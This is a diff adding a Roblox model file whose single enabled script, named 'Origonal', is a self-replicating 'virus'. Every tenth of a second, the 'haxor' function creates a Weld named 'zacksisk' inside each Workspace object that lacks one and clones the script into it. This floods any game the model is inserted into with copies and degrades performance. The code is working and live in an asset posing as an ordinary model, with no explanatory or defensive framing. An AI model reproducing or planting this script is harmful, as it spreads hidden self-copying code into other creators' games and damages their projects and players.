@@ -1,0 +1,40 @@
+<roblox xmlns:xmime="http://www.w3.org/2005/05/xmlmime" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xsi:noNamespaceSchemaLocation="http://www.roblox.com/roblox.xsd" version="4">
+	<Meta name="ExplicitAutoJoints">true</Meta>
+	<External>null</External>
+	<External>nil</External>
+	<Item class="Script" referent="RBX92C7EA4ADF274DD8A0515583043507EB">
+		<Properties>
+			<ProtectedString name="Source"><![CDATA[function haxor()
+	x = game.Workspace:GetChildren()
+	for i = 1, #x do
+		if x[i]:FindFirstChild("zacksisk") == nil then
+			local w = Instance.new("Weld")
+			w.Parent = x[i]
+			w.Name = "zacksisk"
+			s = script:clone()
+			s.Parent = w
+			s.Name = "zacksisk"
+		end
+	end
+end
+
+while true do
+	haxor()
+	wait(.1)
+end]]></ProtectedString>
+			<bool name="Disabled">false</bool>
+			<Content name="LinkedSource"><null></null></Content>
+			<token name="RunContext">0</token>
+			<string name="ScriptGuid">{4DD40E54-D470-414D-8ABC-7648EE575E08}</string>
+			<BinaryString name="AttributesSerialize"></BinaryString>
+			<SecurityCapabilities name="Capabilities">0</SecurityCapabilities>
+			<bool name="DefinesCapabilities">false</bool>
+			<string name="Name">Origonal</string>
+			<int64 name="SourceAssetId">-1</int64>
+			<SharedString name="Tags">yuZpQdnvvUBOTYh1jqZ2cA==</SharedString>
+		</Properties>
+	</Item>
+	<SharedStrings>
+		<SharedString md5="yuZpQdnvvUBOTYh1jqZ2cA=="></SharedString>
+	</SharedStrings>
+</roblox>
